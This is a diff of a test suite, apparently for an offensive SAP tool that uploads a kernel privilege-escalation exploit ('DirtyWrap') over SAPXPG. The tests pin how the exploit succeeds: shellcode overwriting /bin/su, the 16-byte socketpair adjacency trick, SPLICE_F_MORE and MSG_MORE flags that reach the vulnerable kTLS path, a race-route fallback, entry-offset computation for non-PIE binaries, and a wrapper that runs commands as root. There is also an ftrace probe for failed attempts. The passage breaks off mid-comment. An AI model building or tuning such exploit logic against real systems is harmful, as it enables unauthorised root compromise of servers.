@@ -131,25 +131,50 @@ class TestKernelClassifier:
         v, _ = is_dirtywrap_vulnerable("7.5.1-generic")
         assert v is False
 
-    @pytest.mark.parametrize("ver,expected", [
-        # Stable floors (fix released 2026-12-14).  At or above → patched.
-        ("6.1.194", True),   ("6.1.195", False),  ("6.1.200", False),
-        ("6.6.164", True),   ("6.6.165", False),  ("6.6.170", False),
-        ("6.12.121", True),  ("6.12.122", False), ("6.12.130", False),
-        ("6.18.67", True),   ("6.18.68", False),  ("6.18.70", False),
-        ("7.3.8", True),     ("7.3.9", False),    ("7.3.15", False),
+    @pytest.mark.parametrize("ver", [
+        # As of 2026-12-21, NO upstream stable backport has shipped
+        # (kernel.org tips are 6.1.168 / 6.6.144 / 6.12.109 / 6.18.61 /
+        # 7.3.2, all below where a backport would land).  Every kernel
+        # in-range is vulnerable; vendor-only backports must be caught
+        # by the runtime changelog probe, NOT by this function.
+        "6.1.168", "6.1.200",
+        "6.6.144", "6.6.170",
+        "6.12.109", "6.12.130",
+        "6.18.61", "6.18.70",
+        "7.3.2", "7.3.15",
     ])
-    def test_stable_series_floor(self, ver, expected):
+    def test_stable_series_vulnerable_until_backport_ships(self, ver):
         from sapmap_dirtywrap import is_dirtywrap_vulnerable
-        v, _ = is_dirtywrap_vulnerable(f"{ver}-generic")
-        assert v is expected, f"kernel {ver}: want vulnerable={expected}, got {v}"
+        v, r = is_dirtywrap_vulnerable(f"{ver}-generic")
+        assert v is True, (
+            f"kernel {ver}: should be flagged vulnerable until upstream "
+            f"stable backport ships (reason returned: {r!r})"
+        )
+
+    def test_stable_fix_floors_empty_until_backport_ships(self):
+        """Interim-window invariant: table is empty until kernel.org longterm
+        maintainers land the backport.  When they do, populating a floor
+        here should flip these tests — not break them silently."""
+        from sapmap_dirtywrap import _STABLE_FIX_FLOORS
+        assert _STABLE_FIX_FLOORS == {}, (
+            "Stable-fix floors populated: update is_dirtywrap_vulnerable + "
+            "test_stable_series_vulnerable_until_backport_ships + module "
+            "docstring to reflect the new upstream-stable reality."
+        )
 
     def test_sles15_sp7_flagged_with_backport_caveat(self):
-        """SLES 15 SP7 kernel 6.4.0 is in range but SUSE may backport."""
+        """SLES 15 SP7 kernel 6.4.0 is in range.  As of 2026-12-21 no
+        upstream or vendor backport has shipped; the reason string must
+        point the operator at the vendor changelog probe."""
         from sapmap_dirtywrap import is_dirtywrap_vulnerable
         v, r = is_dirtywrap_vulnerable("6.4.0-150700.53.31-default")
         assert v is True
-        assert "sles" in r.lower() or "backport" in r.lower()
+        # Must NOT contain the old "silently backported" wording.
+        assert "silently backported" not in r.lower()
+        # Must direct the operator to the vendor-changelog probe.
+        rlo = r.lower()
+        assert "sles" in rlo or "suse" in rlo
+        assert "changelog" in rlo or "cve-2026-145930" in rlo
 
     def test_unparsable_kernel_reported_cleanly(self):
         from sapmap_dirtywrap import is_dirtywrap_vulnerable
@@ -659,76 +684,86 @@ class TestExploitModule:
         code = compile(m.DIRTYWRAP_SOURCE, "_dirtywrap_exploit.py", "exec")
         ns = {"__name__": "_dirtywrap_exploit_test_namespace"}
         exec(code, ns)
-        # Sanity: the namespace holds the expected top-level names.
-        for name in ("SHELLCODE", "SHELLCODE_LEN", "SU_PATH"):
+        # The vendored-upstream primitive uses PAYLOAD / TARGET.
+        for name in ("PAYLOAD", "TARGET", "TLS_CRYPTO_INFO",
+                     "SPLICE_F_MORE", "MSG_MORE"):
             assert name in ns, f"exec'd namespace is missing {name!r}"
-        assert len(ns["SHELLCODE"]) == ns["SHELLCODE_LEN"]
+        # Writeup-specified shellcode length is exactly 34 bytes.
+        assert len(ns["PAYLOAD"]) == 34, (
+            f"PAYLOAD is {len(ns['PAYLOAD'])} B — upstream is 34")
 
     def test_source_declares_shellcode_length_matches_actual_bytes(self):
-        """The declared SHELLCODE_LEN must equal the number of bytes
-        in the hex-decoded SHELLCODE blob — otherwise the exploit
-        trips its own assertion at import time on the target and never
-        reaches the kTLS primitive (observed on s4hanadev lab run
-        when the two values diverged).
-
-        This is a size invariant, not a size pin: the exact byte count
-        depends on whichever shellcode variant the clean-room notes
-        reference, so we check consistency rather than hardcode a
-        number.  Whenever the shellcode changes, both constants must
-        move together."""
+        """The ``assert len(PAYLOAD) == 34`` at module scope must hold —
+        if the shellcode drifts from upstream, the exploit trips its
+        own assertion at import time on the target and never reaches
+        the kTLS primitive."""
         import re as _re
         import _dirtywrap_exploit as m
         src = m.DIRTYWRAP_SOURCE
-        mo_hex = _re.search(
-            r"SHELLCODE = bytes\.fromhex\(\s*((?:\"[0-9a-f]+\"\s*)+)\)", src)
-        assert mo_hex, "SHELLCODE bytes.fromhex(...) block not found"
-        hex_str = "".join(_re.findall(r'"([0-9a-f]+)"', mo_hex.group(1)))
-        assert len(hex_str) % 2 == 0, "SHELLCODE hex has odd nibble count"
+        mo_block = _re.search(
+            r"PAYLOAD\s*=\s*bytes\.fromhex\(\s*\n(.*?)\n\s*\)",
+            src, _re.DOTALL)
+        assert mo_block, "PAYLOAD bytes.fromhex(...) block not found"
+        chunks = _re.findall(r'"([0-9a-fA-F]+)"', mo_block.group(1))
+        assert chunks, "no hex chunks inside bytes.fromhex(...) block"
+        hex_str = "".join(chunks)
+        assert len(hex_str) % 2 == 0, "PAYLOAD hex has odd nibble count"
         actual_bytes = len(hex_str) // 2
-        mo_len = _re.search(r"SHELLCODE_LEN\s*=\s*(\d+)", src)
-        assert mo_len, "SHELLCODE_LEN declaration not found"
-        declared = int(mo_len.group(1))
-        assert actual_bytes == declared, (
-            f"SHELLCODE_LEN={declared} but bytes.fromhex yields "
-            f"{actual_bytes} bytes — they must agree or the "
-            f"exploit's own assertion trips on target")
+        # Upstream is exactly 34 bytes — both the inline literal and the
+        # assert must agree.
+        assert actual_bytes == 34, (
+            f"PAYLOAD hex yields {actual_bytes} bytes, upstream is 34 — "
+            f"shellcode drifted from the writeup; the module-level "
+            f"assert will trip at import on target")
+        assert _re.search(r"assert\s+len\(PAYLOAD\)\s*==\s*34", src), (
+            "PAYLOAD length assertion missing — if shellcode is edited "
+            "without updating the assert, drift goes undetected")
 
-    def test_source_cites_cleanroom_sources(self):
-        """The exploit MUST carry its clean-room attribution in-source
-        so a reviewer who only sees the delivered file on disk can
-        trace every design decision to a public source."""
-        import _dirtywrap_exploit as m
-        for cite in ("shell-storm", "80a141905909", "linux/tls.h",
-                     "zbt", "xi4oyu"):
-            assert cite in m.DIRTYWRAP_SOURCE, \
-                f"missing clean-room citation for {cite!r}"
-
-    def test_source_does_not_import_upstream_poc(self):
-        """A clean-room implementation MUST NOT import from
-        agusnicco/DirtyWrap.  Disclaimers in prose are fine — the
-        checks here specifically target code-level imports or URL
-        references at line start."""
+    def test_source_cites_upstream_mit_attribution(self):
+        """The vendored source MUST carry the upstream MIT SPDX header,
+        copyright, and a stable reference to the upstream repository so
+        a reviewer who only sees the delivered file on disk can trace
+        provenance and license compliance."""
         import _dirtywrap_exploit as m
         src = m.DIRTYWRAP_SOURCE
-        # Only flag line-start import / from statements (code), not
-        # prose mentions in docstrings or comments.
+        for cite in (
+            "SPDX-License-Identifier: MIT",
+            "Juan Agustin Niccolini",
+            "AgusNicco/DirtyWrap",
+            "CVE-2026-145930",
+            "80a141905909",
+        ):
+            assert cite in src, (
+                f"missing upstream-attribution citation for {cite!r} "
+                f"— the vendored MIT PoC needs its provenance preserved")
+
+    def test_source_does_not_deep_link_upstream_or_agusnicco_repo(self):
+        """The vendored source may reference the upstream repository root
+        (that's the MIT provenance) but must NOT carry per-commit or
+        /blob/ deep links that make it harder to update."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        # Code-level imports from an upstream package would be a build
+        # breakage; disclaim them explicitly even though upstream is
+        # vendored inline (not importable).
         for line in src.splitlines():
             stripped = line.lstrip()
-            assert not stripped.startswith("from agusnicco"), \
-                f"clean-room boundary breach — code-level `from agusnicco` import: {line!r}"
-            assert not stripped.startswith("import agusnicco"), \
-                f"clean-room boundary breach — code-level `import agusnicco`: {line!r}"
-        # URL to a specific file in the upstream repo would suggest
-        # a copy-paste; disclaimers to the repo root are allowed.
-        assert "agusnicco/DirtyWrap/blob/" not in src, \
-            "clean-room boundary breach — direct link to upstream file"
-        assert "raw.githubusercontent.com/agusnicco/DirtyWrap" not in src, \
-            "clean-room boundary breach — raw-content link to upstream file"
+            assert not stripped.startswith("from agusnicco"), (
+                f"illegal code-level import: {line!r}")
+            assert not stripped.startswith("import agusnicco"), (
+                f"illegal code-level import: {line!r}")
+        assert "AgusNicco/DirtyWrap/blob/" not in src, (
+            "do not deep-link to a specific upstream commit — reference "
+            "the repo root so updates track upstream main")
+        assert "raw.githubusercontent.com/AgusNicco/DirtyWrap" not in src, (
+            "do not embed a raw.githubusercontent.com link — repo root "
+            "is enough for license-compliance review")
 
-    def test_source_uses_ctypes_splice_not_bare_os_splice(self):
+    def test_source_uses_libc_splice_not_bare_os_splice(self):
         """os.splice was added in Python 3.10; SAP hosts ship 3.6 (SLES).
-        The exploit must use _splice() with a ctypes fallback, not bare
-        os.splice() calls that crash on older Pythons."""
+        The exploit must call splice via ``libc.splice`` (ctypes CDLL),
+        not the bare ``os.splice`` which crashes AttributeError on older
+        Pythons."""
         import _dirtywrap_exploit as m
         src = m.DIRTYWRAP_SOURCE
         for line in src.splitlines():
@@ -736,14 +771,14 @@ class TestExploitModule:
             if stripped.startswith("#"):
                 continue
             if "os.splice(" in stripped:
-                assert False, \
-                    f"bare os.splice() call found — must use _splice shim: {line!r}"
-        assert "_splice(" in src, \
-            "exploit missing _splice() calls — ctypes shim not wired"
-        assert "ctypes" in src, \
-            "exploit missing ctypes import for splice shim"
-        assert "_NR_SPLICE" in src or "275" in src, \
-            "exploit missing splice syscall number"
+                assert False, (
+                    f"bare os.splice() call found — use libc.splice via "
+                    f"ctypes.CDLL: {line!r}")
+        assert "libc.splice" in src or "libc = ctypes.CDLL" in src, (
+            "exploit missing libc.splice hook — splice() must be called "
+            "via ctypes.CDLL for Python 3.6 compatibility")
+        assert "ctypes" in src, (
+            "exploit missing ctypes import")
 
     def test_sha256_matches_source(self):
         import _dirtywrap_exploit as m
@@ -1072,3 +1107,494 @@ class TestGuiPickerAndRouteWiring:
             "Linux-LPE route does not forward progress_cb — the "
             "operator will see the task label frozen during the "
             "~130-SAPXPG-call DirtyWrap upload")
+
+
+# ===========================================================================
+# ftrace probe (Action 2 of PR #349 follow-up — honest primitive diagnosis)
+# ===========================================================================
+
+class TestFtraceProbe:
+    """The ftrace probe script tells the operator which of three failure
+    modes applies when the exploit runs without overwriting /bin/su:
+    kernel patched, primitive missed the vulnerable function, or sge was
+    evicted before trigger.  These tests pin invariants on the script's
+    shape so a refactor cannot silently drop the diagnostic surface."""
+
+    def test_probe_script_has_shebang(self):
+        from sapmap_dirtywrap import probe_ftrace_script
+        src = probe_ftrace_script()
+        assert src.startswith("#!/bin/bash"), (
+            "probe script must start with a shebang so it runs via "
+            "`./probe.sh` without an explicit interpreter prefix")
+
+    def test_probe_script_tracks_all_four_target_symbols(self):
+        """Any symbol we need to distinguish the three failure modes
+        must be probed.  Dropping one breaks the verdict logic."""
+        from sapmap_dirtywrap import probe_ftrace_script
+        src = probe_ftrace_script()
+        for sym in ("tls_clone_plaintext_msg",
+                    "sk_msg_zerocopy_from_iter",
+                    "sk_msg_memcopy_from_iter",
+                    "tls_push_record",
+                    "tls_sw_sendmsg"):
+            assert sym in src, (
+                f"probe script dropped the {sym} kprobe — verdict "
+                f"logic cannot distinguish all failure modes without it")
+
+    def test_probe_script_exit_codes_match_docstring(self):
+        """0=patched, 1=vulnerable+landed, 2=vulnerable+missed, 10=probe
+        broken.  These are the contract run_ftrace_probe_via_sapxpg
+        parses, so they must stay stable."""
+        from sapmap_dirtywrap import probe_ftrace_script
+        src = probe_ftrace_script()
+        for ec in ("exit 0", "exit 1", "exit 2", "exit 10"):
+            assert ec in src, (
+                f"probe script missing `{ec}` — "
+                f"run_ftrace_probe_via_sapxpg parses these contractually")
+
+    def test_probe_script_cleans_up_kprobes(self):
+        """Operator must be able to re-run the probe without leaked
+        probe state from prior runs.  The script must remove every
+        probe it installed before exiting."""
+        from sapmap_dirtywrap import probe_ftrace_script
+        src = probe_ftrace_script()
+        # Teardown block runs twice: once at startup (clear stale), once
+        # at end (cleanup).  So there are two `echo "-:dw_clone"` lines.
+        assert src.count("echo \"-:$p\"") >= 2, (
+            "probe script does not clean up its kprobe_events entries — "
+            "re-runs will get EEXIST or leak probes across sessions")
+
+    def test_probe_script_handles_missing_debugfs(self):
+        from sapmap_dirtywrap import probe_ftrace_script
+        src = probe_ftrace_script()
+        assert "debugfs not mounted" in src, (
+            "probe script does not detect a missing debugfs mount — "
+            "operator will see a cryptic `kprobe_events not writable`")
+
+    def test_probe_script_requires_root(self):
+        from sapmap_dirtywrap import probe_ftrace_script
+        src = probe_ftrace_script()
+        assert 'id -u' in src and '"0"' in src, (
+            "probe script does not check for root up-front — "
+            "operator will see kprobe_events write failures instead")
+
+    def test_probe_script_names_zerocopy_failure_mode(self):
+        """The whole point of this probe is to distinguish 'zerocopy
+        branch hit' from 'kernel patched' — the verdict must say so."""
+        from sapmap_dirtywrap import probe_ftrace_script
+        src = probe_ftrace_script()
+        assert "zerocopy branch" in src.lower(), (
+            "probe verdict does not name the zerocopy-branch failure "
+            "mode — operator cannot act on 'inconclusive'")
+
+    def test_write_ftrace_probe_to_creates_file(self, tmp_path):
+        from sapmap_dirtywrap import write_ftrace_probe_to, FTRACE_PROBE_SCRIPT
+        out = tmp_path / "probe.sh"
+        returned = write_ftrace_probe_to(str(out))
+        assert returned == str(out)
+        assert out.read_text() == FTRACE_PROBE_SCRIPT
+        # Executable bit on at least owner (0o750 requested).
+        mode = out.stat().st_mode & 0o777
+        assert mode & 0o100, (
+            f"probe file not owner-executable (mode {oct(mode)}) — "
+            f"operator will have to chmod +x by hand")
+
+    def test_run_via_sapxpg_parses_patched_verdict(self):
+        """Verdict parser must recognise the 'symbol absent → patched'
+        branch so a vendor-backported kernel is reported truthfully."""
+        from sapmap_dirtywrap import run_ftrace_probe_via_sapxpg
+        probe_log = (
+            "[probe] kallsyms: clone=0 zc=1 mc=1 push=1 send=1\n"
+            "[probe] VERDICT: tls_clone_plaintext_msg absent from "
+            "/proc/kallsyms — kernel appears patched or function was "
+            "inlined/renamed by vendor\n"
+        )
+        fake = _exec_canned({("cat", None): probe_log.splitlines()})
+        with patch("sapmap_exploit.execute_os_command", side_effect=fake):
+            out = run_ftrace_probe_via_sapxpg(_node())
+        assert out["verdict"] == "patched"
+        assert out["exit_code"] == 0
+        assert out["symbols_present"].get("clone") is False
+        assert out["symbols_present"].get("zc") is True
+
+    def test_run_via_sapxpg_parses_landed_verdict(self):
+        from sapmap_dirtywrap import run_ftrace_probe_via_sapxpg
+        probe_log = (
+            "[probe] kallsyms: clone=1 zc=1 mc=1 push=1 send=1\n"
+            "[probe] hits: clone=4 zc=0 mc=2 push=1 send=6\n"
+            "[probe] VERDICT: tls_clone_plaintext_msg HIT — kernel "
+            "vulnerable and primitive lands.  Overwrite failure "
+            "suggests sge-merge or shellcode-length tuning.\n"
+        )
+        fake = _exec_canned({("cat", None): probe_log.splitlines()})
+        with patch("sapmap_exploit.execute_os_command", side_effect=fake):
+            out = run_ftrace_probe_via_sapxpg(_node())
+        assert out["verdict"] == "vulnerable_landed"
+        assert out["exit_code"] == 1
+        assert out["hit_counts"].get("clone") == 4
+        assert out["hit_counts"].get("send") == 6
+
+    def test_run_via_sapxpg_parses_missed_verdict(self):
+        """The failure mode the 6-agent probe predicted for our current
+        primitive — verdict parser must report it clearly."""
+        from sapmap_dirtywrap import run_ftrace_probe_via_sapxpg
+        probe_log = (
+            "[probe] kallsyms: clone=1 zc=1 mc=1 push=1 send=1\n"
+            "[probe] hits: clone=0 zc=8 mc=0 push=3 send=4\n"
+            "[probe] VERDICT: sk_msg_zerocopy_from_iter HIT, "
+            "tls_clone_plaintext_msg MISSED — primitive took the "
+            "zerocopy branch at tls_sw.c:1023 and bypassed the "
+            "vulnerable function.\n"
+        )
+        fake = _exec_canned({("cat", None): probe_log.splitlines()})
+        with patch("sapmap_exploit.execute_os_command", side_effect=fake):
+            out = run_ftrace_probe_via_sapxpg(_node())
+        assert out["verdict"] == "vulnerable_missed"
+        assert out["exit_code"] == 2
+        assert out["hit_counts"].get("zc") == 8
+        assert out["hit_counts"].get("clone") == 0
+
+
+# ===========================================================================
+# Design A primitive invariants (Action 3 of PR #349 follow-up)
+# ===========================================================================
+#
+# The 6-agent workflow wunb38b18 identified three load-bearing properties
+# the rewritten primitive MUST carry:
+#   (A) pipe_occupancy > 1 at the splice-to-tls_sock moment (vmsplice
+#       filler buffer after the file splice)
+#   (B) SPLICE_F_MORE on the pipe->tls_sock splice so MSG_MORE
+#       propagates and eor stays false
+#   (C) MSG_MORE on the trigger send() so the kernel takes the
+#       non-zerocopy copy branch at tls_sw.c:1023 that reaches
+#       tls_clone_plaintext_msg
+# Any refactor that silently drops one of these regresses the primitive
+# to the broken flags=0 single-buffer form the s4hanadev lab run caught.
+
+class TestVendoredUpstreamPrimitiveInvariants:
+    """Pin the invariants of the writeup-faithful vendored primitive.
+
+    Our earlier Design A clean-room primitive (vmsplice SPLICE_F_GIFT
+    filler page) was architecturally wrong on 6.4+: the trick is not
+    page-granularity adjacency via a filler PAGE, but slab-byte
+    adjacency via 16 bytes through a socketpair.  Ftrace against
+    s4hanadev confirmed Design A took sk_msg_clone's APPEND branch
+    100% of the time.  See scratchpad/dirtywrap_diag_v3.log.  These
+    tests pin the vendored-upstream primitive's load-bearing shape so
+    a well-meaning refactor can't silently regress to Design A.
+    """
+
+    def test_primitive_uses_socketpair_not_vmsplice_filler(self):
+        """The deterministic-route adjacency trick is 16 bytes via a
+        socketpair + splice — NOT a vmsplice SPLICE_F_GIFT filler
+        page.  The 16-byte path goes through the same per-thread
+        kmalloc allocator as msg_en, which is what makes
+        sk_msg_clone's address-adjacency shortcut succeed; the
+        vmsplice page comes from a separate allocator and can never
+        satisfy the MERGE check."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        assert "socketpair" in src, (
+            "primitive lost the socketpair plumbing — the 16-byte "
+            "adjacency trick is what triggers the sk_msg_clone merge")
+        assert "SPLICE_F_GIFT" not in src, (
+            "vmsplice SPLICE_F_GIFT filler is the Design A mistake — "
+            "that filler page sits in a different allocator from msg_en "
+            "and can NEVER satisfy the sk_msg_clone MERGE condition")
+
+    def test_primitive_uses_exact_16_byte_adjacency(self):
+        """The writeup is specific: 16 bytes exactly.  15 or 17 miss
+        (the 16 is the GCM-128 tag size — eating the first chunk's
+        tag reservation is what aligns the next chunk's start with
+        the previous chunk's end)."""
+        import _dirtywrap_exploit as m
+        import re as _re
+        src = m.DIRTYWRAP_SOURCE
+        # The deterministic route sends 16 * b"C" before the splice.
+        assert _re.search(r"16\s*\*\s*b[\"']C[\"']", src), (
+            "deterministic route lost the 16-byte socketpair send — "
+            "per writeup, 15 or 17 miss the MERGE condition (16 is "
+            "the exact GCM-128 tag size)")
+        # And the pipe->tls splice must splice exactly 16 bytes.
+        # Normalise whitespace on both sides so formatting drift doesn't
+        # break the assertion.
+        norm = src.replace(" ", "").replace("\n", "")
+        assert "sp_b_fd,0,pipe_w,0,16" in norm, (
+            "deterministic route is not splicing exactly 16 bytes "
+            "from the socketpair to the pipe")
+
+    def test_primitive_uses_splice_f_more(self):
+        """The pipe->tls_sock splice must carry SPLICE_F_MORE so the
+        kernel keeps the record open (eor=false) and the subsequent
+        send() MSG_MORE lands on the SAME record that holds the
+        /bin/su page."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        assert "SPLICE_F_MORE" in src, (
+            "SPLICE_F_MORE missing — the pipe->tls_sock splice will "
+            "flush the record and the trigger send lands on a fresh "
+            "one without /bin/su")
+
+    def test_primitive_uses_msg_more_on_trigger_send(self):
+        """The trigger send() must carry MSG_MORE so tls_sw_sendmsg
+        takes the non-zerocopy copy branch and reaches
+        tls_clone_plaintext_msg.  Without it, the send takes the
+        zerocopy branch and never touches the vulnerable function."""
+        import _dirtywrap_exploit as m
+        import re as _re
+        src = m.DIRTYWRAP_SOURCE
+        # The trigger send() must pass MSG_MORE.
+        assert _re.search(
+            r"sock\.send\(PAYLOAD\[pos:pos\s*\+\s*n\]\s*,\s*MSG_MORE\)",
+            src,
+        ), (
+            "trigger send() not using MSG_MORE — exploit will take the "
+            "zerocopy branch at tls_sw.c:1023 and bypass "
+            "tls_clone_plaintext_msg")
+
+    def test_primitive_has_race_route_helper_thread(self):
+        """Pre-6.5 kernels (and those without tls_sw_sendmsg_splice
+        backported) need the race route — a helper thread whose two
+        sends interleave with the splices.  Pin it so the fallback
+        stays available."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        for cite in ("race_sender", "threading.Thread",
+                     "sys.setswitchinterval"):
+            assert cite in src, (
+                f"race route plumbing missing: {cite!r} not in source "
+                f"— pre-6.5 kernels will get a deterministic-only "
+                f"attempt that silently misses the primitive")
+
+    def test_primitive_bounds_wall_clock_budget(self):
+        """The overwrite loop MUST have an explicit wall-clock
+        deadline.  Upstream loops forever; our SAPMAP-driven delivery
+        needs a bounded timeout so sapmap_dirtywrap can surface a
+        clean failure message instead of hanging the SAPXPG session."""
+        import _dirtywrap_exploit as m
+        import re as _re
+        src = m.DIRTYWRAP_SOURCE
+        mo = _re.search(r"EXPLOIT_TIMEOUT\s*=\s*([\d.]+)", src)
+        assert mo, (
+            "EXPLOIT_TIMEOUT missing — without a wall-clock bound the "
+            "primitive loops forever on a patched kernel and sapmap's "
+            "SAPXPG call never returns")
+        budget = float(mo.group(1))
+        # Writeup reports <1 s on every tested distribution; give at
+        # least 2 s headroom + at most 60 s to keep the operator
+        # feedback loop tight.
+        assert 2.0 <= budget <= 60.0, (
+            f"EXPLOIT_TIMEOUT={budget} outside sane bounds [2, 60] s")
+
+    def test_primitive_pageboundary_chunking(self):
+        """Writes are capped at ``min(remaining, 4096 - (entry_off+pos) % 4096)``
+        so a single primitive cycle never straddles a page boundary.
+        If the payload crosses a page, the loop handles it as multiple
+        passes."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        # Normalise whitespace so the minified check matches regardless
+        # of formatting drift.
+        norm = src.replace(" ", "").replace("\n", "")
+        assert "4096-(entry_off+pos)%4096" in norm, (
+            "page-boundary clamp missing — a payload that spans two "
+            "pages would need two separate wraps, one per page")
+
+    def test_primitive_rechecks_progress_with_first_wrong_byte(self):
+        """The retry mechanism is ``first_wrong_byte()`` — re-read
+        /bin/su after each pass and loop until the full payload is in
+        place.  Pre-rewrite Design A used MAX_ROUNDS which capped
+        retries and never re-read the file."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        assert "first_wrong_byte" in src, (
+            "retry mechanism missing — must re-read /bin/su via "
+            "first_wrong_byte() after each primitive pass")
+        # And drop from deterministic to race route only when the
+        # deterministic pass made no progress.
+        assert ("deterministic and nxt == pos" in src
+                or "deterministic and nxt==pos" in src.replace(" ", "")), (
+            "deterministic->race fallback gate missing — must only "
+            "switch routes when a pass made no progress")
+
+    def test_primitive_names_candidate_causes_on_timeout(self):
+        """When the wall budget runs out, the die() message must name
+        the main candidate causes so the operator knows where to look
+        next (kernel patched / LSM / pre-6.5 missing backport)."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        # The timeout die() message must reference the upstream fix
+        # commit and point at the kernel-source path for verification.
+        for keyword in ("80a141905909", "tls_sw.c",
+                        "tls_clone_plaintext_msg"):
+            assert keyword in src, (
+                f"timeout die() message missing {keyword!r} — operator "
+                f"cannot route to the right diagnostic")
+
+    def test_primitive_source_stays_under_sapxpg_delivery_budget(self):
+        """The exploit source is hex-chunk delivered over SAPXPG.
+        A source over ~40KB means hundreds of SAPXPG calls on upload.
+        Writeup-vendored source is ~15KB; pin a soft ceiling so a
+        careless refactor cannot silently 10x the upload cost."""
+        import _dirtywrap_exploit as m
+        assert m.DIRTYWRAP_SIZE < 40 * 1024, (
+            f"DIRTYWRAP_SOURCE is {m.DIRTYWRAP_SIZE} B — over the "
+            f"40KB soft ceiling.  Uploads will take "
+            f"~{m.DIRTYWRAP_SIZE//125} SAPXPG calls at 250 hex chars/call")
+
+    def test_entry_point_computed_by_walking_pt_load_not_hardcoded(self):
+        """s4hanadev lab target has /usr/bin/su as EXEC (non-PIE) with
+        e_entry=0x400078 and PT_LOAD p_vaddr=0x400000, so the file offset
+        of _start is 0x78 — NOT 0x400078.  Upstream's primitive hardcodes
+        ``entry_off = e_entry`` (PIE assumption) and splices from EOF.
+
+        The adapter must walk PT_LOAD program headers and compute
+        ``entry_off = p_offset + (e_entry - p_vaddr)`` for the segment
+        that contains e_entry and has PF_X set."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        # Must read PT_LOAD headers (e_phoff / e_phnum).
+        for marker in ("e_phoff", "e_phnum", "PT_LOAD"):
+            assert marker in src, (
+                "primitive doesn't walk PT_LOAD — would mis-compute "
+                "entry_off on non-PIE targets like s4hanadev's "
+                "/usr/bin/su lab stub (e_entry=0x400078 vs actual "
+                "file offset 0x78)")
+        # And must do the arithmetic (p_offset + (e_entry - p_vaddr))
+        # rather than just using e_entry.
+        assert "p_vaddr" in src and "p_offset" in src, (
+            "PT_LOAD walk is incomplete — need p_offset + "
+            "(e_entry - p_vaddr) translation")
+        # The naked upstream pattern (reading only the 8-byte e_entry
+        # and never looking at program headers) must not survive.
+        import re as _re
+        assert not _re.search(
+            r"entry_off\s*=\s*int\.from_bytes\(os\.pread\(target,\s*8,\s*24\)",
+            src,
+        ), ("upstream's PIE-only ``entry_off = int.from_bytes(pread(target,8,24))`` "
+            "is back — restore the PT_LOAD walk; non-PIE targets break without it")
+
+    def test_first_wrong_byte_defends_against_short_read(self):
+        """When entry_off points past EOF (e.g. e_entry mistakenly used
+        as a file offset on a non-PIE binary), ``os.pread`` returns an
+        empty or short bytes object.  ``cur[0]`` then raises IndexError,
+        which escapes to the BaseException wrapper and produces a
+        truncated SAPXPG stderr tail instead of a clean timeout die.
+
+        The guard clause must return early on short reads so the
+        primitive loops cleanly until EXPLOIT_TIMEOUT."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        # The short-read guard must be present.
+        assert "if len(cur) < len(PAYLOAD):" in src, (
+            "first_wrong_byte has no short-read guard — an entry_off "
+            "past EOF (non-PIE miscompute) raises IndexError and bypasses "
+            "the EXPLOIT_TIMEOUT clean-exit path")
+
+    def test_run_command_as_root_wrapper_present(self):
+        """SAPMAP adaptation: instead of upstream's os.execl (which
+        replaces the python process with /bin/su), we fork+execv
+        /bin/su on a pty, pipe the operator command in, and poll for
+        the result file.  Pin that this wrapper is wired in."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        assert "def run_command_as_root" in src, (
+            "SAPMAP adaptation layer is missing run_command_as_root — "
+            "the upstream os.execl would replace python with /bin/su "
+            "and sapmap_dirtywrap could never read the result file")
+        # And the primitive loop must END by calling it (not with execl).
+        assert "os.execl(TARGET" not in src, (
+            "upstream os.execl(TARGET, TARGET) remains in source — it "
+            "replaces the python process, bypassing run_command_as_root")
+        assert "ok = run_command_as_root(cmd_file, result_file)" in src, (
+            "primitive loop is not calling run_command_as_root at the end")
+
+    def test_main_wraps_bare_exceptions_into_status_file(self):
+        """A Python traceback goes to stderr and is truncated by SAPXPG's
+        128-byte buffer.  Pin that main() runs under a BaseException
+        handler that copies the full traceback into _STATUS_FH so
+        sapmap_dirtywrap can read it back."""
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        assert "except BaseException" in src, (
+            "main() must sit under an except BaseException handler to "
+            "capture non-OSError tracebacks (ValueError in ctypes "
+            "marshallers, AttributeError on missing shims, etc.)")
+        assert "traceback as _tb" in src or "import traceback" in src, (
+            "the exception handler must capture traceback.format_exc() so "
+            "the full traceback lands in the status file")
+        # And it must still write to the status file (not just stderr).
+        tail = src[src.rfind("except BaseException"):]
+        assert "_STATUS_FH" in tail, (
+            "the uncaught-exception handler must write the traceback to "
+            "_STATUS_FH, not only stderr — SAPXPG truncates stderr to "
+            "~128 bytes so an stderr-only trace is unreadable")
+
+    def test_source_is_syntactically_valid_and_dies_without_format_errors(self):
+        """Compile-check every die()/log() format-string in the exploit
+        source.  On the s4hanadev run-2 live test the didn't-stick die()
+        had 3 %-specifiers but only 2 args, so the TypeError escaped past
+        every OSError-only guard and surfaced as 'uncaught exception' —
+        exactly the wrapper we added to capture it, but hiding the real
+        operator-facing message.
+
+        Enumerate every "% (...)" tuple-formatting site and verify the
+        tuple arity matches the %-specifier count in the preceding
+        string.  Also sanity-check the source compiles."""
+        import ast, re
+        import _dirtywrap_exploit as m
+        src = m.DIRTYWRAP_SOURCE
+        # 1. Must parse as Python.
+        try:
+            ast.parse(src, filename="<dirtywrap-source>")
+        except SyntaxError as e:
+            raise AssertionError(
+                "DIRTYWRAP_SOURCE is not valid Python: %s" % e)
+
+        # 2. For every `"...formatstring..." % (tuple,)` site, check that
+        # the %-spec count in the format string equals the tuple arity.
+        # Walk the AST — regex-based matching can't handle multi-line
+        # implicit string concatenation like the didn't-stick die().
+        tree = ast.parse(src)
+        errors = []
+        for node in ast.walk(tree):
+            # Match: <string constant> % <tuple>
+            if not isinstance(node, ast.BinOp):
+                continue
+            if not isinstance(node.op, ast.Mod):
+                continue
+            # Left side: a string constant (possibly from implicit
+            # concatenation of several Str nodes — ast folds those into
